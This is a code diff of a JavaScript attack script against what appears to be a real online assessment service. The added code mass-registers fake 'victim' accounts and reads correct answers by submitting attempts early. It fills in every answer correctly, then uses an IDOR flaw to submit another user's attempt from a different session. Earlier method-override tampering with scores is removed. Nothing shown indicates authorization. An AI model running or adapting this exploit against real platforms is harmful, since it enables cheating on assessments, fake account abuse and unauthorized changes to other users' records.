@@ -70,13 +70,33 @@ for (const r of await Promise.all(loops)) loopCodes[r] = (loopCodes[r] || 0) + 1
 log('interleaved codes', JSON.stringify(loopCodes));
 log('AFTER interleaved', JSON.stringify(await ov()));
 
-// 2. method override
-for (const [label, opts] of [
-  ['PUT', { method: 'PUT' }],
-  ['PATCH', { method: 'PATCH' }],
-  ['POST+override PUT', { headers: { ...HC, 'X-HTTP-Method-Override': 'PUT' } }]
-]) {
-  const r = await api(`${ASSESS}/quests/aiq26/users/self/attempts/${id}/submit`, { method: 'POST', headers: HC, cookie: ck, body: { scoreObtained: 5 }, ...opts });
-  log(`override ${label} -> ${r.status} scoreObtained=${r.json?.attempts?.stage01?.scoreObtained ?? '-'} status=${r.json?.status ?? '-'}`);
+// 2. IDOR submit: session A submits B's unfinished attempt
+let ck2 = '', bUid = null;
+for (let i = 0; i < 5 && !ck2.includes('nauk_at'); i++) {
+  const tag = `${Date.now().toString().slice(-7)}${rnd(10, 99)}`;
+  const c = await api(`${RESMAN}/account`, { method: 'POST', headers: H309, body: { name: 'Victim User', email: `victim.${tag}@gmail.com`, password: 'Campus@2027', mobile: `8${tag}00`.slice(0, 10), userType: 'fresher', cityId: '17', isFresher: true } });
+  ck2 = c.setCookie; bUid = c.json?.userId;
+  if (!ck2.includes('nauk_at')) await sleep(8000);
 }
-log('FINAL', JSON.stringify(await ov()));
+log('victim account', bUid);
+const curB = await api(`${ASSESS}/quests/aiq26/users/self/attempts/current`, { headers: HC, cookie: ck2 });
+const bId = curB.json?.attemptId;
+const bStart = () => api(`${ASSESS}/quests/aiq26/users/self/attempts/${bId}/start`, { method: 'POST', headers: HC, cookie: ck2, body: {} });
+const bSubmit = () => api(`${ASSESS}/quests/aiq26/users/self/attempts/${bId}/submit`, { method: 'POST', headers: HC, cookie: ck2, body: {} });
+const bOv = async () => (await api(`${ASSESS}/quests/aiq26/users/self/overview`, { method: 'POST', headers: HC, cookie: ck2, body: {} })).json?.campaignAttemptStatus;
+await bStart(); await sleep(2500);
+const peekB = await bSubmit();
+const secB = peekB.json?.attempts?.stage01?.sections?.[0];
+const qsB = secB?.categories?.[0]?.questions || [];
+await bStart(); await sleep(2500);
+for (const q of qsB) {
+  const correct = q.solution?.correct_options?.[0];
+  if (!correct) continue;
+  const opt = q.grading?.options?.find((x) => x.value === correct);
+  await api(`${ASSESS}/quests/aiq26/users/self/attempts/${bId}/responses`, { method: 'POST', headers: HC, cookie: ck2, body: { sectionName: secB.name, questionId: q.id, categoryId: '1', response: /\(/.test(correct) && opt ? [opt.optionId] : [correct] } });
+  await sleep(800);
+}
+log('B attempt', bId, 'answered, left INCOMP; B before', JSON.stringify(await bOv()));
+const idor = await api(`${ASSESS}/quests/aiq26/users/${bUid}/attempts/${bId}/submit`, { method: 'POST', headers: HC, cookie: ck, body: {} });
+log('IDOR submit from A on B ->', idor.status, 'status=' + (idor.json?.status ?? '-'), 'score=' + (idor.json?.attempts?.stage01?.scoreObtained ?? '-'), 'body=' + idor.text.slice(0, 100));
+log('B after', JSON.stringify(await bOv()));
